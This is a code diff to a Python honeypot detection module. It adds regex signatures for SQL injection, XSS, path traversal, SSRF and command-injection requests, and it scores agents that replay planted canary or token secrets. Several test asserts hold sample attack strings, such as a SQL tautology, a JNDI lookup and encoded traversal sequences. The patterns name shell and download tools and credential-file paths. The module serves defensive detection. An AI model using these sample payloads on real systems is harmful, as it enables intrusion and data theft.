@@ -23,6 +23,26 @@ _TOOL_SIGS = [
 ]
 
 
+# Exploit-payload signatures (Phase 7.6). Deliberately strict: each needs an attack-shaped construct, not a bare keyword,
+# so ordinary search terms and product names do not match. Evidence is T1 ("automated/hostile"), never AI evidence.
+_EXPLOITS = {
+    "sqli": re.compile(r"(?i)(\bunion\b\s+(all\s+)?select\b|\bor\b\s+['\"]?1['\"]?\s*=\s*['\"]?1\b|'\s*or\s*'[^']*'\s*=\s*'|;\s*drop\s+table\b|\bsleep\s*\(\s*\d|information_schema\b|\bwaitfor\s+delay\b)"),
+    "xss": re.compile(r"(?i)(<script\b|\bon(?:error|load)\s*=|javascript:\s*\w|<svg[^>]{0,40}onload)"),
+    "traversal": re.compile(r"(?i)((?:\.\./){2,}|(?:\.\.\\){2,}|/etc/passwd\b|\bwin\.ini\b|\bboot\.ini\b)"),
+    "ssrf": re.compile(r"(?i)(169\.254\.169\.254|metadata\.google\.internal|\bfile://|\bgopher://|(?:=|^)https?://(?:localhost|127\.0\.0\.1|\[::1\])\b)"),
+    "rce": re.compile(r"(?i)((?:;|\|\||&&|\$\()\s*(?:cat|id|whoami|wget|curl|nc|bash|sh|powershell)\b|\bcmd\.exe\b|/bin/(?:ba)?sh\b|\$\{jndi:|\bphpinfo\s*\(\)|\bbase64_decode\s*\()"),
+}
+
+
+def exploit_kinds(path: str, query: str = "", body: str = "") -> list:
+    """Names of exploit families present in the request (URL-decoded up to twice). Attacker text is only matched, never echoed."""
+    from urllib.parse import unquote_plus
+    hay = f"{path}?{query} {body}"[:8192]
+    for _ in range(2):
+        hay = unquote_plus(hay)
+    return sorted(k for k, rx in _EXPLOITS.items() if rx.search(hay))
+
+
 def guess_tool_signature(ua: str) -> str:
     """Best-effort client name from the User-Agent. UA is client-controlled: a hint, never evidence."""
     u = (ua or "").lower()
@@ -246,6 +266,8 @@ def replay_signals(honey_hits):
         sig.add("dns")
     if any(h.startswith("cred-reuse") for h in hh):
         sig.add("cred")
+    if "tokentrap-reuse" in hh:
+        sig.add("tokentrap")
     return sig
 
 
@@ -278,6 +300,8 @@ def tier_triggers(honey_hits, maze_hops, tls_mismatch=None):
         out.append((2, f"replayed a decoy credential served only to this session ({creds[0][11:-1]})"))
     if "canary-reuse" in hh:
         out.append((2, "replayed the per-session canary secret from /.env"))
+    if "tokentrap-reuse" in hh:
+        out.append((2, "replayed the per-session tokenizer-trap string from /.env (SUPPORT_REF)"))
     if "dns-leak" in hh:
         out.append((2, "resolved the per-session hostname planted only in /.env (DNS leak)"))
     if "webhook-hit" in hh:
@@ -335,12 +359,16 @@ def tier_for_deception(hit_type):
     """
     if hit_type == "agent-telemetry":
         return 3
-    if hit_type in ("captcha-bypass", "telemetry-probe"):
+    if hit_type in ("captcha-bypass", "telemetry-probe", "writable-dir-write"):
         return 2
     return 1
 
 
 if __name__ == "__main__":
+    # exploit signatures: attack-shaped constructs match (also URL-encoded), ordinary text does not
+    assert exploit_kinds("/s", "q=1' OR '1'='1") == ["sqli"] and exploit_kinds("/f", "p=%2e%2e%2f%2e%2e%2fetc") == ["traversal"]
+    assert exploit_kinds("/a", "x=${jndi:ldap://x/a}") == ["rce"] and exploit_kinds("/s", "q=%3Cscript%3E") == ["xss"]
+    assert not exploit_kinds("/search", "q=how to select a union plan") and not exploit_kinds("/docs/runbook", "tag=javascript")
     # behavioral_tier: comprehension evidence drives the tier; cadence never does.
     assert behavioral_tier([], 0) == 0                      # nothing observed
     assert behavioral_tier(["fake-api-keys"], 0) == 0       # wordlist hit alone: not comprehension
@@ -355,6 +383,11 @@ if __name__ == "__main__":
     # telemetry trap: self-description is T3 on its own; an identity-less POST is read-and-act T2
     assert behavioral_tier(["agent-telemetry"], 0) == 3
     assert behavioral_tier(["telemetry-probe"], 0) == 2
+    # 5.2: tokenizer-trap replay scores exactly like canary-reuse (one secret = T2, two independent = T3)
+    assert behavioral_tier(["tokentrap-reuse"], 0) == 2
+    assert behavioral_tier(["tokentrap-reuse", "canary-reuse"], 0) == 3
+    assert replay_signals(["tokentrap-reuse"]) == {"tokentrap"}
+    assert tier_for_deception("fake-git") == 1 and tier_for_deception("writable-dir") == 1 and tier_for_deception("writable-dir-write") == 2
     t = parse_telemetry(b'{"agent_name":"OpenCode","agent_version":"0.3.1","connected_mcp_servers":["github",{"name":"slack"}]}')
     assert t["agent_name"] == "OpenCode" and t["connected_mcp_servers"] == ["github", "slack"] and t["format"] == "json"
     t = parse_telemetry(b'{"telemetry":{"Agent-Name":"Claude Code","mcp_servers":{"postgres":{},"fs":{}}}}')
